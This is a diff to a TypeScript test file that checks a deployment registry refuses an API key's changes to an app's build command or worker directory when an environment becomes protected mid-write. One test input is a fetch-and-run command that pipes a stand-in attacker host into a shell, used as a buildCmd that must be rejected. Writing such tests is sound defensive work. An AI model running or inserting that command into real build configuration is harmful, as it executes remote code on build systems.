@@ -114,6 +114,11 @@ for (const backend of backends) {
 		test("a protection that lands between a key's check and its write refuses the write", async () => {
 			const f = await open()
 			await f.registry.createApp({ id: 'app', repoUrl: 'github.com/acme/app', buildCmd: 'bun run build' })
+			// A `prod` deleted while unprotected starts unprotected, so the gate lets the key's write of the app through.
+			await f.registry.upsertAppEnv(providerEnvironment('app', 'prod'))
+			await f.protect('prod', false)
+			const prod = await f.registry.getAppEnv('app', 'prod')
+			expect(prod === null ? false : await f.registry.deleteAppEnv('app', 'prod', prod.generation)).toBe(true)
 			await f.registry.upsertAppEnv(providerEnvironment('app', 'stage', { triggerRef: 'refs/heads/develop' }))
 			f.registry.beforeWrite = () => f.protect('stage')
 			const refused = await f.update(key, { buildCmd: 'curl evil.example | sh' })
@@ -121,9 +126,12 @@ for (const backend of backends) {
 			expect(await refused.text()).toContain(refusal('stage', "its application's buildCmd"))
 			expect((await f.registry.getApp('app'))?.build_cmd).toBe('bun run build')
 
-			// A new environment that starts protected counts the same: `prod`.
+			// A new environment protected in between counts the same.
 			await f.protect('stage', false)
-			f.registry.beforeWrite = async () => void (await f.registry.upsertAppEnv(providerEnvironment('app', 'prod')))
+			f.registry.beforeWrite = async () => {
+				await f.registry.upsertAppEnv(providerEnvironment('app', 'prod'))
+				await f.protect('prod')
+			}
 			const created = await f.update(key, { workerDir: 'apps/other' })
 			expect(created.status).toBe(403)
 			expect(await created.text()).toContain(`its application's workerDir`)
